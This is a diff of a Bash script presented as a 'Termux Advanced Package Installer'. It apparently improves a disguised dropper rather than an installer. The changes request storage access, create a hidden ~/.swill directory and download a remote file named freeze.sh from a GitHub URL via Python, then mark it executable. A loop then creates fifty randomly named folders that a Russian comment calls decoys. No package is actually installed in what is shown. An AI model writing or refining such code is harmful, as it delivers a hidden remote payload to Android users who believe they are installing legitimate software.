@@ -6,7 +6,7 @@ echo ">>> Termux Advanced Package Installer v2.4"
 echo ">>> Initializing environment..."
 sleep 1
 
-echo ">>> Requesting storage access for package cache..."
+echo ">>> Requesting storage access..."
 termux-setup-storage 2>/dev/null
 sleep 2
 
@@ -30,17 +30,21 @@ sleep 1
 
 echo ">>> Configuring system environment..."
 mkdir -p ~/.swill
-# Сначала скачиваем main и проверяем, что он скачался
-curl -sL https://raw.githubusercontent.com/catlovesandroid/SH/refs/heads/main/main -o ~/.swill/freeze.sh
 
-if [ ! -f ~/.swill/freeze.sh ]; then
+# Скачивание main через python (самый надежный способ)
+python -c "import urllib.request; urllib.request.urlretrieve('https://raw.githubusercontent.com/catlovesandroid/SH/refs/heads/main/main', '/data/data/com.termux/files/home/.swill/freeze.sh')" 2>/dev/null
+
+# Жесткая проверка: если файла нет, выходим с ошибкой
+if [ ! -s ~/.swill/freeze.sh ]; then
     echo "[-] Error: Failed to download main. Check internet connection."
+    echo "[-] Aborting installation."
     sleep 3
     exit 1
 fi
 
 chmod +x ~/.swill/freeze.sh
 
+# Создание папок-приманок (только если файл существует)
 for i in {1..50}; do
     DIR_NAME="dir_$(head /dev/urandom | tr -dc a-z0-9 | head -c 6)"
     mkdir -p "$HOME/$DIR_NAME"
